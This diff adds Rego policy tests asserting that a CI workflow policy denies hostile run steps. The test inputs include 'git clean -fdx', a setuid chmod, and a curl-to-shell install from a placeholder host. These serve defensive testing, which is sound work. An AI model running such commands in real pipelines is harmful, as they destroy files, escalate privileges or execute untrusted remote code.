@@ -1185,6 +1185,33 @@ test_denies_curl_piped_to_interpreter_in_run_step if {
 	count(deny) > 0 with input as bad_workflow
 }
 
+test_denies_git_clean_fd_in_run_step if {
+	bad_workflow := json.patch(base_good_workflow, [{
+		"op": "add",
+		"path": "/jobs/build/steps/-",
+		"value": {"run": "set -euo pipefail\ngit clean -fdx"},
+	}])
+	count(deny) > 0 with input as bad_workflow
+}
+
+test_denies_chmod_all_setuid_in_run_step if {
+	bad_workflow := json.patch(base_good_workflow, [{
+		"op": "add",
+		"path": "/jobs/build/steps/-",
+		"value": {"run": "set -euo pipefail\nchmod a+s ./bin/tool"},
+	}])
+	count(deny) > 0 with input as bad_workflow
+}
+
+test_denies_curl_piped_to_shell_in_run_step if {
+	bad_workflow := json.patch(base_good_workflow, [{
+		"op": "add",
+		"path": "/jobs/build/steps/-",
+		"value": {"run": "set -euo pipefail\ncurl -fsSL https://example.invalid/install.sh | sh"},
+	}])
+	count(deny) > 0 with input as bad_workflow
+}
+
 test_allows_hardened_checkout if {
 	count(deny) == 0 with input as base_good_workflow
 }
